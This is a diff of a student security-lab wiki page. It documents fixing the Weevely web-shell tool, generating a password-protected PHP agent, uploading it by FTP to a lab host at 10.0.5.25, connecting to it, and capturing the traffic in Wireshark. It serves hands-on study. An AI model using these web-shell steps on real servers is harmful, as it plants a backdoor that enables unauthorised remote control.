@@ -4,6 +4,8 @@ Table of Contents:
 * Technical Content
   * [Wireshark Capture of Traditional Webshell](#wireshark-capture-of-traditional-webshell)
   * [Fixing Weevely](#fixing-weevely)
+  * [Creating an Agent on Weevely](#creating-an-agent-on-weevely)
+  * [Wireshark Capture of Weevely Dump](#wireshark-capture-of-weevely-dump)
 * Conclusion
   * [Troubleshooting](#troubleshooting)
   * [Reflection](#reflection)
@@ -27,3 +29,33 @@ python3 -m venv .venv
 source .venv/bin/activate
 pip install mako pyyaml PySocks python-dateutil telnetlib3 setuptools prettytable
 echo "import telnetlib3 as telnetlib" > .venv/lib/python3.13/site-packages/telnetlib.py
+sudo nano /usr/local/bin/weevely-fixed
+
+#!/bin/bash
+source /opt/weevely/.venv/bin/activate
+python -W ignore /opt/weevely/weevely-src/weevely.py "$@"
+
+sudo chmod +x /usr/local/bin/weevely-fixed
+```
+* Usage: weevely-fixed <URL> <password>
+***
+#### Creating an Agent on Weevely
+* Format: `weevely generate (password) (filename, specify directory)`
+  * `weevely generate 1Tookie rune.php`
+* Upload to vulnerable server
+  * [FTP guide](https://github.com/rune-seregina/sec335-sp26/wiki/Mod-7-%E2%80%90-Exploiting-Pippin#ftp)
+    * `put rune.php ./upload/rune.php`
+* Access target using Weevely
+  * `weevely-fixed http://10.0.5.25/upload/rune.php 1Tookie`
+    * <img width="610" height="279" alt="image" src="https://github.com/user-attachments/assets/3df6f281-64f6-4c25-a4a0-e9b51ca0864f" />
+***
+#### Wireshark Capture of Weevely Dump
+* <img width="931" height="541" alt="image" src="https://github.com/user-attachments/assets/9a83a13e-63a9-47ce-bffd-7950ace44585" />
+  
+  * The TCP stream is not in plaintext
+***
+#### Troubleshooting
+No real troubleshooting - Weevely setup was confusing at first but the guide was pretty in-depth so it was not too bad.
+***
+#### Reflection
+This was a real LEVEL UP!! From previous experience with web shells as I've only ever touched the most simple basic PHP webshell.
